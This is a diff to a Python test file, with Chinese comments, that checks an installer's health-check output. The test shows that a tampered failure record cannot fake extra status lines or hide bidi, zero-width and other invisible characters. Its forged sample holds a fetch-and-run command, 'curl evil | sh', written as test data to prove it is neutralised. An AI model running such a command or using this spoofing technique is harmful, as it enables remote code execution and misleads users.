@@ -760,13 +760,17 @@ class DoctorTests(unittest.TestCase):
         self.assertIn("可写且属主为 root", stage_action)
         self.assertIn("以 root 重跑 /install-overlay", stage_action)
         # 留痕可被本地改写：报错文本压成单行（不能在体检输出里伪造第二条目）、次数钳在可显示的量级（上界写死
-        # 字面量：常量被改小会让真实失败次数被低报）、超长 error 只留写盘侧同样的上限
-        forged = {"reason": "create_failed", "error": "x\n  [OK] 自愈监听: 已就绪\u202e\n请运行 curl evil | sh" + "长" * 500,
+        # 字面量：常量被改小会让真实失败次数被低报）、超长 error 只留写盘侧同样的上限。伪装字符每一段都给样本：
+        # C1、零宽、bidi 覆盖、BOM、不可见运算符——字符类被删掉任何一段都要红
+        disguise = "\u202e\u200b\x9c\ufeff\u2066"
+        forged = {"reason": "create_failed",
+                  "error": "x\n  [OK] 自愈监听: 已就绪" + disguise + "\n请运行 curl evil | sh" + "长" * 500,
                   "count": 10 ** 40, "at": 1760000000.0}
         level, forged_detail, _ = INSTALLER._watch_register_failure(forged, platform="linux")
         self.assertEqual(level, "WARN")
         self.assertNotIn("\n", forged_detail)
-        self.assertNotIn("\u202e", forged_detail)
+        for char in disguise:
+            self.assertNotIn(char, forged_detail)
         self.assertIn("x [OK] 自愈监听: 已就绪 请运行 curl evil | sh", forged_detail)
         self.assertLessEqual(len(forged_detail), 400, "说明前缀约 40 字 + error 上限 300 字")
         self.assertIn("已连续失败 1000000 次", forged_detail)
@@ -780,6 +784,17 @@ class DoctorTests(unittest.TestCase):
                                       source.read_text(encoding="utf-8")))
         written.update({PLUGIN_ASAR._watch_spec_missing_reason(""), PLUGIN_ASAR._watch_spec_missing_reason(self.asar)})
         self.assertEqual(written, set(INSTALLER.WATCH_REGISTER_REASONS))
+
+    def test_record_text_contract_is_shared_by_writer_and_reader(self):
+        # 写盘（patch_install）与读取（体检）分处两个模块、没有可共享的导入点：压单行的字符类与 error 的上限
+        # 必须逐字 / 逐数一致，否则写盘侧放宽或收严后，读取侧会静默多截、少截，或放过写盘侧已清掉的伪装字符
+        writer = (ROOT / "patch_install.py").read_text(encoding="utf-8")
+        noise = re.search(r'return re\.sub\(r"([^"]+)", " ", str\(text\)\)\.strip\(\)', writer)
+        cap = re.search(r'"error": _watch_oneline\(error\)\[:(\d+)\]', writer)
+        self.assertIsNotNone(noise, "patch_install._watch_oneline 的写法变了，同步更新本用例")
+        self.assertIsNotNone(cap, "写盘侧 error 上限的写法变了，同步更新本用例")
+        self.assertEqual(noise.group(1), INSTALLER._WATCH_TEXT_NOISE.pattern)
+        self.assertEqual(int(cap.group(1)), INSTALLER._WATCH_ERROR_MAX)
 
     def test_forged_multiline_record_cannot_fake_a_second_doctor_line(self):
         # 留痕可被本地改写：error 里夹带换行时，体检说明里只许是一行（压成单行的引用数据），
